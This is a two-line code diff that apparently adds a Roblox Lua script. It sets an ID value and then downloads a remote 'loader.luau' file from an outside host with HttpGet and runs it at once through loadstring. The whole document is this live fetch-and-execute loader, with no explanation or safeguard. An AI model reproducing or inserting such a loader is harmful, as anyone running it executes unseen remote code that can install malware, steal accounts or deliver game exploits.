@@ -1,0 +1,2 @@
+ID="89fe4687-34d7-4dd1-a0a8-6297c101c9f6";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()
